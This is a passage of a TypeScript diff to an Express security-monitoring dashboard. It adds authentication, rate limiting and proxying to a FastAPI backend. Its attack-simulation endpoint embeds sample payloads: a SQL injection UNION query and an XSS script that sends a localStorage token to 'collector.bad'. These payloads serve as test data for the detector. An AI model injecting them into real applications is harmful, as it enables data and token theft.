+  const wsProto = parsed.protocol === 'https:' ? 'wss:' : 'ws:';
+  return `${wsProto}//${parsed.host}/ws/alerts?ticket=${encodeURIComponent(ticket)}`;
+}
+
+function stopFastApiWsBridge(): void {
+  if (wsReconnectTimer) {
+    clearTimeout(wsReconnectTimer);
+    wsReconnectTimer = null;
+  }
+  wsConnecting = false;
+  wsReconnectAttempt = 0;
+  if (fastApiWs) {
+    const target = fastApiWs;
+    fastApiWs = null;
+    try {
+      target.close();
+    } catch {
+      // Ignore close error
+    }
+  }
+}
+
+function scheduleFastApiWsReconnect(): void {
+  if (wsReconnectTimer || activeDataMode !== 'fastapi' || !FASTAPI_BACKEND_URL || sseClients.size === 0) {
+    return;
+  }
+  const delayMs = Math.min(15_000, 1000 * 2 ** Math.min(wsReconnectAttempt, 4));
+  wsReconnectTimer = setTimeout(() => {
+    wsReconnectTimer = null;
+    void ensureFastApiWsBridge();
+  }, delayMs);
+}
+
+async function ensureFastApiWsBridge(): Promise<void> {
+  if (activeDataMode !== 'fastapi' || !FASTAPI_BACKEND_URL || sseClients.size === 0) {
+    return;
+  }
+  if (
+    wsConnecting ||
+    (fastApiWs && (fastApiWs.readyState === WebSocket.OPEN || fastApiWs.readyState === WebSocket.CONNECTING))
+  ) {
+    return;
+  }
+
+  wsConnecting = true;
+  try {
+    const ticketResp = await callFastApi('/api/v1/auth/ws-ticket', { method: 'POST' });
+    if (!ticketResp.ok) {
+      throw new Error(`ws-ticket HTTP ${ticketResp.status}`);
+    }
+    const ticketData = (await ticketResp.json()) as { ticket?: string };
+    if (!ticketData.ticket) {
+      throw new Error('ws-ticket missing ticket');
+    }
+
+    const ws = new WebSocket(buildFastApiWsUrl(ticketData.ticket));
+    fastApiWs = ws;
+
+    ws.addEventListener('open', () => {
+      wsConnecting = false;
+      wsReconnectAttempt = 0;
+    });
+
+    ws.addEventListener('message', async (ev) => {
+      try {
+        const parsed = typeof ev.data === 'string' ? JSON.parse(ev.data) : ev.data;
+        broadcast('alert', parsed);
+      } catch {
+        // Ignore unparseable WS frame
+      }
+      if (sseClients.size > 0 && activeDataMode === 'fastapi') {
+        const snap = await resolveCurrentSnapshot();
+        broadcast('snapshot', snap);
+      }
+    });
+
+    const handleDisconnect = () => {
+      wsConnecting = false;
+      if (fastApiWs === ws) {
+        fastApiWs = null;
+      }
+      wsReconnectAttempt = Math.min(wsReconnectAttempt + 1, 5);
+      scheduleFastApiWsReconnect();
+    };
+
+    ws.addEventListener('close', handleDisconnect);
+    ws.addEventListener('error', handleDisconnect);
+  } catch (err) {
+    wsConnecting = false;
+    wsReconnectAttempt = Math.min(wsReconnectAttempt + 1, 5);
+    console.warn('[WS-BRIDGE] FastAPI WebSocket bridge reconnect scheduled:', err instanceof Error ? err.message : err);
+    scheduleFastApiWsReconnect();
+  }
+}
+
+async function callFastApi(
+  apiPath: string,
+  init: RequestInit = {},
+): Promise<globalThis.Response> {
+  if (!FASTAPI_BACKEND_URL) {
+    throw new Error('FASTAPI_BACKEND_URL chưa được cấu hình.');
+  }
+  const fastApiPassword = (process.env.FASTAPI_ADMIN_PASSWORD || ENV_ADMIN_PASSWORD).trim();
+  const ensureToken = async () => {
+    if (cachedFastApiToken) return cachedFastApiToken;
+    if (!fastApiPassword) {
+      throw new Error('Thiếu FASTAPI_ADMIN_PASSWORD để xác thực với backend FastAPI.');
+    }
+    const loginRes = await fetch(`${FASTAPI_BACKEND_URL}/api/v1/auth/login`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ password: fastApiPassword }),
+    });
+    if (!loginRes.ok) {
+      throw new Error(`Không thể xác thực với FastAPI (${loginRes.status}).`);
+    }
+    const loginJson = (await loginRes.json()) as { token?: string };
+    cachedFastApiToken = loginJson.token || '';
+    return cachedFastApiToken;
+  };
+
+  let token = await ensureToken();
+  const send = (bearer: string) =>
+    fetch(`${FASTAPI_BACKEND_URL}${apiPath}`, {
+      ...init,
+      headers: {
+        ...(init.headers || {}),
+        Authorization: `Bearer ${bearer}`,
+      },
+    });
+
+  let resp = await send(token);
+  if (resp.status === 401) {
+    cachedFastApiToken = '';
+    token = await ensureToken();
+    resp = await send(token);
+  }
+  return resp;
+}
+
+async function resolveCurrentSnapshot(): Promise<SentinelSnapshot> {
+  if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+    try {
+      const resp = await callFastApi('/api/v1/snapshot');
+      if (resp.ok) {
+        const live = (await resp.json()) as SentinelSnapshot;
+        return {
+          ...live,
+          dataSourceMode: 'fastapi',
+          fastapiConfigured: true,
+          roadmap: state.roadmap,
+        };
+      }
+    } catch {
+      // Fallback safely to simulation mode with clear indicator if FastAPI unreachable
+    }
+  }
+  return computeSnapshot();
+}
+
 async function startServer() {
+  validateExpressStartupSecurity();
+
   const app = express();
-  app.use(express.json({ limit: '1mb' }));
+  app.use(express.json({ limit: '256kb' }));
+
+  app.use('/api', (req: Request, res: Response, next: NextFunction) => {
+    if (IS_PRODUCTION && req.path !== '/health' && !hasDirectTlsCertificates() && !isRequestHttps(req)) {
+      res.status(403).json({
+        error: 'Môi trường production yêu cầu kết nối HTTPS cho thông tin xác thực và API quản trị.',
+      });
+      return;
+    }
+    const clientIp = resolveTrustedIp(req);
+    if (!checkRateLimit(`api:${clientIp}`, 180)) {
+      res.status(429).json({ error: 'Vượt quá giới hạn tần suất yêu cầu (Rate limit).' });
+      return;
+    }
+    next();
+  });
 
   app.get('/api/health', (_req: Request, res: Response) => {
     res.json({ status: 'ok', service: 'appsec-sentinel' });
   });
 
-  app.get('/api/snapshot', (_req: Request, res: Response) => {
-    expireBlockedIps();
-    res.json(computeSnapshot());
+  app.get('/api/auth/status', (_req: Request, res: Response) => {
+    const stored = loadClaimedAdminCredential();
+    const setupAllowed = !(IS_PRODUCTION && Boolean(FASTAPI_BACKEND_URL));
+    const setupRequired = setupAllowed && !ENV_ADMIN_PASSWORD && stored === null;
+    res.json({
+      setupRequired,
+      bootstrapRequired: setupRequired && IS_PRODUCTION,
+      isProduction: IS_PRODUCTION,
+      fastapiConfigured: Boolean(FASTAPI_BACKEND_URL),
+    });
   });
 
-  app.get('/api/stream', (req: Request, res: Response) => {
+  app.post('/api/auth/setup', (req: Request, res: Response) => {
+    const clientIp = resolveTrustedIp(req);
+    if (!checkRateLimit(`auth:${clientIp}`, 10)) {
+      res.status(429).json({ error: 'Quá nhiều lần thử xác thực. Vui lòng đợi 1 phút.' });
+      return;
+    }
+    const setupBlockedByPolicy = Boolean(ENV_ADMIN_PASSWORD) || (IS_PRODUCTION && Boolean(FASTAPI_BACKEND_URL));
+    if (setupBlockedByPolicy) {
+      res.status(403).json({ error: 'Mật khẩu quản trị đã được cấu hình qua môi trường máy chủ.' });
+      return;
+    }
+    if (loadClaimedAdminCredential() !== null) {
+      res.status(409).json({ error: 'Mật khẩu quản trị ban đầu đã được thiết lập trước đó.' });
+      return;
+    }
+    const { password, bootstrapToken } = req.body as { password?: string; bootstrapToken?: string };
+    if (IS_PRODUCTION) {
+      const cleanBootstrap = typeof bootstrapToken === 'string' ? bootstrapToken.trim() : '';
+      if (!verifyBootstrapToken(cleanBootstrap)) {
+        res.status(403).json({
+          error:
+            'Mã Bootstrap không hợp lệ hoặc bị thiếu. Trong môi trường production cần SOC_BOOTSTRAP_TOKEN hoặc mã khởi tạo một lần từ log máy chủ.',
+        });
+        return;
+      }
+    }
+    const minLen = IS_PRODUCTION ? 10 : 6;
+    const cleanPass = typeof password === 'string' ? password.trim() : '';
+    if (cleanPass.length < minLen || cleanPass.length > 128 || INSECURE_PASSWORDS.has(cleanPass.toLowerCase())) {
+      res.status(400).json({
+        error: `Mật khẩu phải từ ${minLen}–128 ký tự và không dùng mật khẩu yếu mặc định.`,
+      });
+      return;
+    }
+    saveClaimedAdminCredential(cleanPass);
+    clearBootstrapToken();
+    const token = issueBearerToken('soc-admin');
+    res.json({ ok: true, token });
+  });
+
+  app.post('/api/auth/login', (req: Request, res: Response) => {
+    const clientIp = resolveTrustedIp(req);
+    if (!checkRateLimit(`auth:${clientIp}`, 10)) {
+      res.status(429).json({ error: 'Quá nhiều lần thử đăng nhập. Vui lòng đợi 1 phút.' });
+      return;
+    }
+    const { password } = req.body as { password?: string };
+    const cleanPass = typeof password === 'string' ? password.trim() : '';
+    const stored = loadClaimedAdminCredential();
+    if (!ENV_ADMIN_PASSWORD && !stored) {
+      res.status(409).json({ error: 'Chưa thiết lập mật khẩu quản trị lần đầu.' });
+      return;
+    }
+    if (!cleanPass || !verifyPasswordConstantTime(cleanPass, ENV_ADMIN_PASSWORD, stored)) {
+      res.status(401).json({ error: 'Mật khẩu quản trị không chính xác.' });
+      return;
+    }
+    const token = issueBearerToken('soc-admin');
+    res.json({ ok: true, token });
+  });
+
+  const requireAuth = (req: Request, res: Response, next: () => void) => {
+    const header = req.headers.authorization;
+    if (!header || !header.startsWith('Bearer ')) {
+      res.status(401).json({ error: 'Yêu cầu đăng nhập quản trị (Authorization Bearer).' });
+      return;
+    }
+    const token = header.slice(7).trim();
+    const verified = verifyBearerToken(token);
+    if (!verified) {
+      res.status(401).json({ error: 'Phiên đăng nhập không hợp lệ hoặc đã hết hạn.' });
+      return;
+    }
+    (req as Request & { authPayload?: { sub: string; exp: number; jti: string } }).authPayload = verified;
+    next();
+  };
+
+  app.post('/api/auth/logout', requireAuth, (req: Request, res: Response) => {
+    const authPayload = (req as Request & { authPayload?: { exp: number; jti: string } }).authPayload;
+    if (authPayload) {
+      pruneRevokedTokens();
+      revokedTokens.set(authPayload.jti, authPayload.exp);
+    }
+    res.json({ ok: true });
+  });
+
+  app.post('/api/mode', requireAuth, async (req: Request, res: Response) => {
+    const { mode } = req.body as { mode?: 'simulation' | 'fastapi' };
+    if (mode === 'fastapi' && !FASTAPI_BACKEND_URL) {
+      res.status(400).json({ error: 'Chưa cấu hình FASTAPI_BACKEND_URL trên máy chủ.' });
+      return;
+    }
+    if (mode === 'fastapi' || mode === 'simulation') {
+      activeDataMode = mode;
+      if (mode === 'simulation') {
+        stopFastApiWsBridge();
+      } else if (sseClients.size > 0) {
+        void ensureFastApiWsBridge();
+      }
+    }
+    const snapshot = await resolveCurrentSnapshot();
+    broadcast('snapshot', snapshot);
+    res.json({ ok: true, mode: activeDataMode, snapshot });
+  });
+
+  app.get('/api/snapshot', requireAuth, async (_req: Request, res: Response) => {
+    expireBlockedIps();
+    res.json(await resolveCurrentSnapshot());
+  });
+
+  app.get('/api/stream', requireAuth, async (req: Request, res: Response) => {
     res.setHeader('Content-Type', 'text/event-stream');
     res.setHeader('Cache-Control', 'no-cache');
     res.setHeader('Connection', 'keep-alive');
     res.flushHeaders();
 
     sseClients.add(res);
-    res.write(`event: snapshot\ndata: ${JSON.stringify(computeSnapshot())}\n\n`);
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      void ensureFastApiWsBridge();
+    }
+    res.write(`event: snapshot\ndata: ${JSON.stringify(await resolveCurrentSnapshot())}\n\n`);
 
     const keepAlive = setInterval(() => {
-      res.write(': keepalive\n\n');
+      try {
+        res.write(': keepalive\n\n');
+      } catch {
+        clearInterval(keepAlive);
+        sseClients.delete(res);
+        if (sseClients.size === 0) {
+          stopFastApiWsBridge();
+        }
+      }
     }, 20_000);
 
     req.on('close', () => {
       clearInterval(keepAlive);
       sseClients.delete(res);
+      if (sseClients.size === 0) {
+        stopFastApiWsBridge();
+      }
     });
   });
 
-  app.post('/api/ingest', (req: Request, res: Response) => {
-    const { sourceIp, method, endpoint, payload } = req.body as {
-      sourceIp?: string;
+  const asyncHandler =
+    (fn: (req: Request, res: Response, next: NextFunction) => Promise<void>) =>
+    (req: Request, res: Response, next: NextFunction) => {
+      Promise.resolve(fn(req, res, next)).catch(next);
+    };
+
+  app.post('/api/ingest', requireAuth, asyncHandler(async (req: Request, res: Response) => {
+    const { method, endpoint, payload } = req.body as {
       method?: string;
       endpoint?: string;
       payload?: string;
     };
-    if (!sourceIp || !endpoint || !payload) {
-      res.status(400).json({ error: 'Thiếu trường bắt buộc: sourceIp, endpoint hoặc payload.' });
+    if (!endpoint || !payload) {
+      res.status(400).json({ error: 'Thiếu trường bắt buộc: endpoint hoặc payload.' });
       return;
     }
-    const cleanIp = String(sourceIp).trim();
-    if (net.isIP(cleanIp) === 0) {
-      res.status(400).json({ error: 'Địa chỉ IP nguồn không đúng định dạng IPv4 hoặc IPv6.' });
-      return;
+    const trustedIp = resolveTrustedIp(req);
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/ingest', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'X-Forwarded-For': trustedIp,
+            'X-Real-IP': trustedIp,
+          },
+          body: JSON.stringify({
+            method: String(method || 'POST').toUpperCase(),
+            endpoint: String(endpoint).trim(),
+            payload: String(payload),
+            origin: 'Dashboard Live Ingest',
+          }),
+        });
+        const json = await resp.json();
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) {
+          broadcast('snapshot', snapshot);
+        }
+        res.status(resp.status).json({ ...json, snapshot });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
     }
+
     const result = ingestDetection({
-      sourceIp: cleanIp,
+      sourceIp: trustedIp,
       method: String(method || 'POST').toUpperCase(),
       endpoint: String(endpoint).trim(),
       payload: String(payload),
+      isSimulated: false,
     });
     res.json({
       detected: Boolean(result.event),
@@ -909,9 +1756,15 @@ async function startServer() {
       blockNote: result.blockNote,
       snapshot: computeSnapshot(),
     });
-  });
+  }));
 
-  app.post('/api/simulate', (req: Request, res: Response) => {
+  app.post('/api/simulate', requireAuth, (req: Request, res: Response) => {
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      res.status(400).json({
+        error: 'Không thể chạy kịch bản mô phỏng khi đang kết nối FastAPI Live. Hãy chuyển về Chế độ Mô phỏng để thử nghiệm.',
+      });
+      return;
+    }
     const { scenario, sourceIp } = req.body as { scenario?: string; sourceIp?: string };
     const ip = (sourceIp || '').trim();
 
@@ -924,6 +1777,7 @@ async function startServer() {
         endpoint: '/api/v1/orders?id=104',
         payload: "id=104' UNION SELECT id, email, password_hash FROM accounts--",
         forcedType: 'SQLi',
+        isSimulated: true,
       });
       res.json({ ok: true, scenario, ...result, snapshot: computeSnapshot() });
       return;
@@ -938,6 +1792,7 @@ async function startServer() {
         endpoint: '/api/v1/feedback',
         payload: '{"message":"<script>fetch(\'https://collector.bad/steal?t=\'+localStorage.token)</script>"}',
         forcedType: 'XSS',
+        isSimulated: true,
       });
       res.json({ ok: true, scenario, ...result, snapshot: computeSnapshot() });
       return;
@@ -952,9 +1807,10 @@ async function startServer() {
         origin: 'RO · Mô phỏng tấn công',
         method: 'POST',
         endpoint: '/api/v1/auth/login',
-        payload: `{"username":"root","password":"***","attempts_in_60s":${burst}}`,
+        payload: `{"username":"root","password":"[REDACTED]","attempts_in_60s":${burst}}`,
         forcedType: 'Brute-force',
         burstCount: burst,
+        isSimulated: true,
       });
       res.json({ ok: true, scenario, ...result, snapshot: computeSnapshot() });
       return;
@@ -972,6 +1828,7 @@ async function startServer() {
         payload: `burst_rate=${burst} req/10s · syn_flood=false · ua=curl/8.5`,
         forcedType: 'DDoS',
         burstCount: burst,
+        isSimulated: true,
       });
       res.json({ ok: true, scenario, ...result, snapshot: computeSnapshot() });
       return;
@@ -991,7 +1848,7 @@ async function startServer() {
         id: generateUniqueId('EVT', existingEventIds),
         timestamp: new Date().toISOString(),
         sourceIp: '10.0.4.15',
-        origin: 'Host nội bộ · app-node-01',
+        origin: 'Mô phỏng · app-node-01',
         method: 'FS_WRITE',
         endpoint: targetFile.path,
         attackType: 'FIM',
@@ -1002,6 +1859,7 @@ async function startServer() {
         matchedPattern: 'SHA256_MISMATCH',
         status: 'Logged',
         autoBlocked: false,
+        isSimulated: true,
       };
       state.events.unshift(fimEvent);
       saveState(state);
@@ -1013,9 +1871,33 @@ async function startServer() {
     res.status(400).json({ error: 'Kịch bản mô phỏng không hợp lệ.' });
   });
 
-  app.patch('/api/events/:id', (req: Request, res: Response) => {
+  app.patch('/api/events/:id', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     const { id } = req.params;
     const { action } = req.body as { action?: 'acknowledge' | 'block_ip' };
+
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi(`/api/v1/events/${encodeURIComponent(id)}`, {
+          method: 'PATCH',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ action }),
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string; [k: string]: unknown };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok && data.ok !== false) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ...data,
+          ok: resp.ok && data.ok !== false,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
+
     const event = state.events.find((e) => e.id === id);
     if (!event) {
       res.status(404).json({ error: 'Không tìm thấy sự kiện.' });
@@ -1055,9 +1937,9 @@ async function startServer() {
     }
 
     res.status(400).json({ error: 'Hành động không hợp lệ.' });
-  });
+  }));
 
-  app.post('/api/firewall/block', (req: Request, res: Response) => {
+  app.post('/api/firewall/block', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     const { ip, reason, layer, ttlMinutes } = req.body as {
       ip?: string;
       reason?: string;
@@ -1068,6 +1950,32 @@ async function startServer() {
     if (!trimmedIp || net.isIP(trimmedIp) === 0) {
       res.status(400).json({ error: 'Địa chỉ IP không đúng định dạng IPv4 hoặc IPv6.' });
       return;
+    }
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/firewall/block', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            ip: trimmedIp,
+            reason: (reason || '').trim() || 'Chặn thủ công qua SOC',
+            layer: layer || 'WAF Nginx',
+            ttl_minutes: Number.isFinite(ttlMinutes) ? Number(ttlMinutes) : 60,
+          }),
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string; [k: string]: unknown };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ...data,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
     }
     const result = applyBlockIp({
       ip: trimmedIp,
@@ -1083,9 +1991,9 @@ async function startServer() {
     }
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, entry: result.entry, snapshot: computeSnapshot() });
-  });
+  }));
 
-  app.delete('/api/firewall/block/:ip', (req: Request, res: Response) => {
+  app.delete('/api/firewall/block/:ip', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     let targetIp = '';
     try {
       targetIp = decodeURIComponent(req.params.ip);
@@ -1093,18 +2001,83 @@ async function startServer() {
       res.status(400).json({ error: 'Tham số IP không hợp lệ.' });
       return;
     }
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi(`/api/v1/firewall/block/${encodeURIComponent(targetIp)}`, {
+          method: 'DELETE',
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
     state.blockedIps = state.blockedIps.filter((item) => item.ip !== targetIp);
     saveState(state);
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, snapshot: computeSnapshot() });
-  });
+  }));
 
-  app.post('/api/firewall/whitelist', (req: Request, res: Response) => {
+  app.post('/api/firewall/resync', requireAuth, asyncHandler(async (_req: Request, res: Response) => {
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/firewall/resync', { method: 'POST' });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string; [k: string]: unknown };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ...data,
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
+    expireBlockedIps();
+    const snapshot = computeSnapshot();
+    broadcast('snapshot', snapshot);
+    res.json({ ok: true, snapshot });
+  }));
+
+  app.post('/api/firewall/whitelist', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     const { ip, label } = req.body as { ip?: string; label?: string };
     const trimmedIp = (ip || '').trim();
     if (!trimmedIp || net.isIP(trimmedIp) === 0) {
       res.status(400).json({ error: 'Địa chỉ IP không đúng định dạng IPv4 hoặc IPv6.' });
       return;
+    }
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/firewall/whitelist', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ ip: trimmedIp, label: (label || '').trim() || 'IP tin cậy' }),
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
     }
     if (!state.whitelist.some((w) => w.ip === trimmedIp)) {
       state.whitelist.unshift({
@@ -1117,9 +2090,9 @@ async function startServer() {
     saveState(state);
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, snapshot: computeSnapshot() });
-  });
+  }));
 
-  app.delete('/api/firewall/whitelist/:ip', (req: Request, res: Response) => {
+  app.delete('/api/firewall/whitelist/:ip', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     let targetIp = '';
     try {
       targetIp = decodeURIComponent(req.params.ip);
@@ -1127,19 +2100,65 @@ async function startServer() {
       res.status(400).json({ error: 'Tham số IP không hợp lệ.' });
       return;
     }
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi(`/api/v1/firewall/whitelist/${encodeURIComponent(targetIp)}`, {
+          method: 'DELETE',
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
     state.whitelist = state.whitelist.filter((w) => w.ip !== targetIp);
     saveState(state);
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, snapshot: computeSnapshot() });
-  });
+  }));
 
-  app.post('/api/fim', (req: Request, res: Response) => {
+  app.post('/api/fim', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     const { path: filePath, service } = req.body as { path?: string; service?: string };
     const cleanPath = (filePath || '').trim();
     if (!cleanPath) {
       res.status(400).json({ error: 'Vui lòng nhập đường dẫn tệp cần giám sát.' });
       return;
     }
+
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/fim', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            path: cleanPath,
+            service: (service || '').trim() || 'Watched App Service',
+          }),
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string; [k: string]: unknown };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ...data,
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
+
     if (state.fimFiles.some((f) => f.path === cleanPath)) {
       res.status(409).json({ error: 'Đường dẫn tệp này đã có trong danh sách giám sát FIM.' });
       return;
@@ -1153,31 +2172,90 @@ async function startServer() {
       currentSha256: hash,
       lastChecked: new Date().toISOString(),
       status: 'Verified',
+      isSimulated: true,
     };
     state.fimFiles.push(entry);
     saveState(state);
     broadcast('snapshot', computeSnapshot());
-    res.json({ ok: true, file: entry, snapshot: computeSnapshot() });
-  });
+    res.json({ ok: true, isSimulated: true, file: entry, snapshot: computeSnapshot() });
+  }));
 
-  app.post('/api/fim/scan', (_req: Request, res: Response) => {
+  app.post('/api/fim/scan', requireAuth, asyncHandler(async (_req: Request, res: Response) => {
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/fim/scan', { method: 'POST' });
+        const data = (await resp.json().catch(() => ({}))) as {
+          checked_count?: number;
+          modified_count?: number;
+          missing_count?: number;
+          detail?: string;
+          error?: string;
+        };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ok: resp.ok,
+          checkedCount: data.checked_count ?? 0,
+          modifiedCount: data.modified_count ?? 0,
+          missingCount: data.missing_count ?? 0,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
     const now = new Date().toISOString();
     for (const file of state.fimFiles) {
       file.lastChecked = now;
     }
     saveState(state);
     broadcast('snapshot', computeSnapshot());
-    res.json({ ok: true, checkedCount: state.fimFiles.length, snapshot: computeSnapshot() });
-  });
+    res.json({ ok: true, isSimulated: true, checkedCount: state.fimFiles.length, snapshot: computeSnapshot() });
+  }));
 
-  app.post('/api/fim/:id/restore', (req: Request, res: Response) => {
+  app.post('/api/fim/:id/restore', requireAuth, asyncHandler(async (req: Request, res: Response) => {
+    const { mode } = req.body as {
+      mode?: 'recheck_file' | 'accept_new_baseline' | 'restore_baseline' | 'reset_simulation';
+    };
+    const normalizedMode = mode === 'accept_new_baseline' ? 'accept_new_baseline' : 'recheck_file';
+
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi(`/api/v1/fim/${encodeURIComponent(req.params.id)}/restore`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ mode: normalizedMode }),
+        });
+        const data = (await resp.json().catch(() => ({}))) as {
+          detail?: string;
+          error?: string;
+          message?: string;
+          [k: string]: unknown;
+        };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ...data,
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
+
     const file = state.fimFiles.find((f) => f.id === req.params.id);
     if (!file) {
       res.status(404).json({ error: 'Không tìm thấy tệp FIM.' });
       return;
     }
-    const { mode } = req.body as { mode?: 'restore_baseline' | 'accept_new_baseline' };
-    if (mode === 'accept_new_baseline') {
+    if (normalizedMode === 'accept_new_baseline') {
       file.baselineSha256 = file.currentSha256;
     } else {
       file.currentSha256 = file.baselineSha256;
@@ -1187,10 +2265,43 @@ async function startServer() {
     file.lastChecked = new Date().toISOString();
     saveState(state);
     broadcast('snapshot', computeSnapshot());
-    res.json({ ok: true, file, snapshot: computeSnapshot() });
-  });
+    res.json({ ok: true, isSimulated: true, file, snapshot: computeSnapshot() });
+  }));
 
-  app.post('/api/vulns/scan', (_req: Request, res: Response) => {
+  app.post('/api/vulns/scan', requireAuth, asyncHandler(async (_req: Request, res: Response) => {
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi('/api/v1/vulns/scan', { method: 'POST' });
+        const data = (await resp.json().catch(() => ({}))) as {
+          added_count?: number;
+          resolved_count?: number;
+          findings?: unknown[];
+          detail?: string;
+          error?: string;
+        };
+        const snapshot = await resolveCurrentSnapshot();
+        if (!resp.ok) {
+          res.status(resp.status).json({
+            ok: false,
+            error: data.detail || data.error || `Quét lỗ hổng thất bại (HTTP ${resp.status}).`,
+            snapshot,
+          });
+          return;
+        }
+        broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ok: true,
+          addedCount: data.added_count ?? 0,
+          resolvedCount: data.resolved_count ?? 0,
+          total: data.findings?.length ?? 0,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
     const now = new Date().toISOString();
     const extraId = 'CVE-2024-47874';
     let addedCount = 0;
@@ -1210,10 +2321,30 @@ async function startServer() {
     }
     saveState(state);
     broadcast('snapshot', computeSnapshot());
-    res.json({ ok: true, addedCount, total: state.vulns.length, snapshot: computeSnapshot() });
-  });
+    res.json({ ok: true, isSimulated: true, addedCount, total: state.vulns.length, snapshot: computeSnapshot() });
+  }));
 
-  app.patch('/api/vulns/:id', (req: Request, res: Response) => {
